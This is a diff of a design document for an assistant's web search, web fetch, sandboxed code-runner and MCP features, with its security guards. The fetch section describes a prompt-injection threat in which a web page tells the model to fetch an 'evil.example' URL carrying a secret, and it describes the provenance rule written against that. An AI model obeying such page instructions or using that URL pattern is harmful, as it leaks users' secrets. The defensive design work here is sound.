@@ -4,7 +4,7 @@ Status: written 2026-12-05 after Phase 16 closed on `integ/phase-13`
 (`docs/research/2026-12-friday-v2-plan.md` §D Phase 17; owner decisions
 v2-d2: code only through a sandbox, gated; v2-d6: SearXNG sidecar locally
 first); revised the same day after an independent review (REVISE: 6
-major, 8 minor). Integration branch: `integ/phase-13`. Everything stays on this Mac:
+major, 8 minor), APPROVE on round 2 (minors folded in). Integration branch: `integ/phase-13`. Everything stays on this Mac:
 no new published port; the only new listener is a path on the existing
 `127.0.0.1:8001` web port (the MCP endpoint, D9). Every new sidecar is
 behind a compose **profile, off by default** (the Mac has 8 GB and Postgres
@@ -151,13 +151,14 @@ them on in `/connectors`.
   is itself an outbound channel — ADR-021 records the residual risk); it
   is never logged, only its hash
   (`connector.read` audit unchanged). Per-workspace rate limit
-  `WEB_SEARCH_PER_HOUR` (default 60).
+  `WEB_SEARCH_PER_HOUR` (default 60). In a flow `query` is a `scope_field`
+  (literal only).
 - A keyed API provider (Brave/Tavily through the credential vault) is
   **deferred**; the manifest keeps a `provider` setting so it can be added
   without changing the tool.
 
 ### D3 — Web fetch (readability, URL provenance)
-- `web_fetch(url)` GETs one public `http(s)` page from the worker through
+- `web_fetch(url)` GETs one public `http(s)` page from the calling process (web or worker) through
   the Phase 15 executor's guarded dial (generalised from a fixed host to a
   validated URL: DNS name only, every address public, IP-pinned, no proxy
   env, same-host https redirects ≤ 3 with the guard re-run, `text/html` /
@@ -172,7 +173,8 @@ them on in `/connectors`.
   `conversation_id` (an opaque string, empty outside a chat turn);
   `connectors.reads.register_reads`/`perform_read` pass `context` through
   to `execute` and `start_async` for manifests that set `accepts_context`
-  (`web_search`, `web_fetch`, `browser_read`, `browser_screenshot`). The
+  (`web_search`, `web_fetch`, `browser_read`, `browser_screenshot`; the
+  opt-in is added to `connectors/manifest.py` policies). The
   assistant fills it; `connectors` still never imports `assistant`.
 - **Provenance rule (exfiltration guard).** A page can carry instructions
   that ask the model to fetch `https://evil.example/?q=<secret>`. So the
@@ -185,7 +187,8 @@ them on in `/connectors`.
   template ("Bu adresi mesajında yazarsan açarım."). In a flow `url` is a
   `scope_field` (literal only). A delegate child (D7) runs with the
   **parent's** `conversation_id`, so rule (b) applies to URLs its own
-  `web_search` returned; rule (a) never applies to a child (its task text
+  `web_search` returned (a poisoned page can still pre-list a few URLs: a
+  low-bandwidth residual recorded in ADR-021); rule (a) never applies to a child (its task text
   is model-written, so `source_text` is empty).
 - No cookies, no auth headers, no POST: a fetch is anonymous.
 
@@ -275,7 +278,7 @@ them on in `/connectors`.
 - The child gets **its own context**: the task text only (no conversation
   history, no memory overlay, no firm profile), and may call only a closed
   list of read tools: `web_search`, `web_fetch`, `browser_read` and
-  knowledge retrieval (firm). **No `session_search`** and no personal
+  no knowledge retrieval in v1. **No `session_search`** and no personal
   read: a delegate reads untrusted pages, so it must hold no personal data
   it could be talked into sending out through a search query or URL.
   It can never call `agent_delegate` (depth 1), a gated tool or a
@@ -299,7 +302,8 @@ them on in `/connectors`.
   (truncated display, full hash). Approve on web → `dispatch` sends it to
   the runner; the result (stdout/stderr ≤ 16 KB each, exit code, duration)
   is stored on `CodeRun` and shown to the owner on the card
-  (`describe_execution`) and `/approvals` only — no follow-up message and
+  (`describe_execution`) and `/approvals` only (`dispatch` enqueues a
+  Celery task; only the worker reaches the runner, as for `browser_act`) — no follow-up message and
   no model text in v1 (`sandbox` cannot import `assistant`, and a gated
   dispatch runs outside the turn that proposed it).
 - Sidecar `code-runner`, profile `sandbox`: a Friday-written stdlib server.
@@ -308,12 +312,12 @@ them on in `/connectors`.
   the container, reads `CODE_RUNNER_TOKEN` from a root-owned 0400 file into
   memory, then serves. Each job is a fresh child: fork, `setgroups([])`,
   `setgid`/`setuid` to a fixed unprivileged uid (no capabilities left,
-  `no-new-privileges` stops regaining them), then `exec` with
+  `no-new-privileges` stops regaining them), then creates its own job dir under the sticky tmpfs and `exec`s with
   `RLIMIT_CPU` 10 s, `RLIMIT_AS` 256 MB, `RLIMIT_NPROC`, `RLIMIT_FSIZE`
   1 MB, a scrubbed environment, `-I -S` Python, cwd in a per-job tmpfs
   dir, killed at a 15 s wall clock. Container: `read_only`, tmpfs `/tmp`,
   `no-new-privileges`, `pids_limit: 64`, `mem_limit: 384m`, the default
-  seccomp profile, **no egress**: only the internal `sandbox` network
+  seccomp profile, **no egress**: only the `internal: true` `sandbox` network
   (runner + worker). The child shares the runner's network namespace, so
   it can reach the runner's own port and the worker: the runner
   authenticates every request with the token and the worker opens no
@@ -358,7 +362,9 @@ them on in `/connectors`.
     return personal data to an **external** model, so they are off unless
     the token carries the `personal` scope, which the owner ticks at mint
     time under a warning; default scope `firm` only. `memory_search` over
-    MCP is **full-text only** (no query embedding, so no gateway call);
+    MCP is **full-text only**: branch 8 adds `semantic=False` to
+    `memory.retrieval.hybrid.retrieve` (no `_embed`, `query_vector=None`)
+    and a test asserts `ai_core` is never called;
     `session_search` is D6's service.
   - propose: `propose_task(title, notes?)` → a new gated tool
     `task_create` (`ToolSpec`, `create_request(origin=mcp, channel=mcp)`):
@@ -369,7 +375,14 @@ them on in `/connectors`.
     `channel_send`, deploys or purges), at most 10 pending `mcp`-origin
     cards per workspace. Every such card shows "Claude Code önerdi"
     (origin `mcp`); the owner decides on web like any other card. New
-    `Origin.MCP` (choices-only migration).
+    `Origin.MCP` (choices-only migration). `MCP_PROPOSABLE_TOOLS` in v1 is
+    exactly `{"task_create"}`; widening it is a reviewed code change.
+    `task_create` is `proposable=False` (the chat keeps its draft path; the
+    router never proposes it) and reachable only through this list; the
+    task it creates carries a distinct `source="mcp"` shown on the card and
+    the task. `approvals_list` summaries are closed Friday templates. The
+    endpoint checks `Host` against `DJANGO_ALLOWED_HOSTS` and sends no CORS
+    headers.
   - **No** decide, delete, send, run, or settings tool; ADR-004 holds:
     the client can never approve, and `approvals` refuses decisions over
     `mcp` by the existing web-only check.
